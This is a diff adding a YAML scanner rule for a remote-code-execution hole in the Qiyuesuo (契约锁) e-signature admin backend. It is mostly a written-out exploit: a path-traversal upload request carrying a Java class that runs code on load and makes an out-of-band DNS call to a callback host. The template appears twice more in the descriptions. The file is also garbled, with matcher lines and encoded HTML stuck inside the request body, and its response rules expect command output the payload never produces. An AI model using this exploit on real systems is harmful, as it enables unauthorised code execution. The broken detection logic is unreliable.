@@ -1,0 +1,155 @@
+Id:
+VulnIde: 'vuln-Tss-5003'
+Name: '契约锁-电子签署平台管理后台-upload-远程命令执行'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/login/%2e%2e/utask/upload'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_10_2) AppleWebKit/531.2 (KHTML, like Gecko) Chrome/49.0.818.0 Safari/531.2
+      Content-Type: multipart/form-data; boundary=--------------------------{{boundary}}
+    PostData: |-
+      ----------------------------{{boundary}}
+      Content-Disposition: form-data; name="file"; filename="{{filename}}.txt"
+      Content-Type: text/plain
+      package com;
+      import com.qiyuesuo.utask.java.BaseTimerTask;
+      import java.lang.reflect.Method;
+      public class sleepPayload extends BaseTimerTask {
+      static {
+      try {
+      //Runtime.getRuntime().exec(new String[]{"ping","{{interactsh-url}}"});
+      java.net.InetAddress.getByName("{{interactsh-url}}");
+      }catch (Exception e){}
+      }
+      }
+      ----------------------------{{boundary}}--
+      matchers:
+      - type: word
+      part: interactsh_protocol
+      words:
+      - "dns"
+      %3C/pre%3E
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】契约锁-电子签署平台管理后台-upload-远程命令执行
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E %3Cpre class="brush:bash;toolbar:false"%3Eid: qiyuesuo-upload-rce
+  info:
+   name: qiyuesuo-upload-rce
+   author: qiyuesuo-upload-rce
+  variables:
+   filename: "{{to_lower(rand_base(10))}}"
+   boundary: "{{to_lower(rand_base(20))}}"
+  requests:
+   - raw:
+   - |
+   POST /login/%2e%2e/utask/upload HTTP/1.1
+   Host: {{Hostname}}
+   User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_10_2) AppleWebKit/531.2 (KHTML, like Gecko) Chrome/49.0.818.0 Safari/531.2
+   Content-Type: multipart/form-data; boundary=--------------------------{{boundary}}
+   ----------------------------{{boundary}}
+   Content-Disposition: form-data; name="file"; filename="{{filename}}.txt"
+   Content-Type: text/plain
+   package com; 
+   import com.qiyuesuo.utask.java.BaseTimerTask; 
+   import java.lang.reflect.Method; 
+   public class sleepPayload extends BaseTimerTask { 
+   static { 
+   try { 
+   //Runtime.getRuntime().exec(new String[]{"ping","{{interactsh-url}}"});
+   java.net.InetAddress.getByName("{{interactsh-url}}");
+   }catch (Exception e){} 
+   } 
+   }
+   -
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-6499）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=106499
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 契约锁-电子签署平台管理后台-upload-远程命令执行
+    Description: |
+      【语料描述】契约锁-电子签署平台管理后台-upload-远程命令执行
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E %3Cpre class="brush:bash;toolbar:false"%3Eid: qiyuesuo-upload-rce
+      info:
+       name: qiyuesuo-upload-rce
+       author: qiyuesuo-upload-rce
+      variables:
+       filename: "{{to_lower(rand_base(10))}}"
+       boundary: "{{to_lower(rand_base(20))}}"
+      requests:
+       - raw:
+       - |
+       POST /login/%2e%2e/utask/upload HTTP/1.1
+       Host: {{Hostname}}
+       User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_10_2) AppleWebKit/531.2 (KHTML, like Gecko) Chrome/49.0.818.0 Safari/531.2
+       Content-Type: multipart/form-data; boundary=--------------------------{{boundary}}
+       ----------------------------{{boundary}}
+       Content-Disposition: form-data; name="file"; filename="{{filename}}.txt"
+       Content-Type: text/plain
+       package com; 
+       import com.qiyuesuo.utask.java.BaseTimerTask; 
+       import java.lang.reflect.Method; 
+       public class sleepPayload extends BaseTimerTask { 
+       static { 
+       try { 
+       //Runtime.getRuntime().exec(new String[]{"ping","{{interactsh-url}}"});
+       java.net.InetAddress.getByName("{{interactsh-url}}");
+       }catch (Exception e){} 
+       } 
+       }
+       -
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-6499）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-6499)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-6499). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
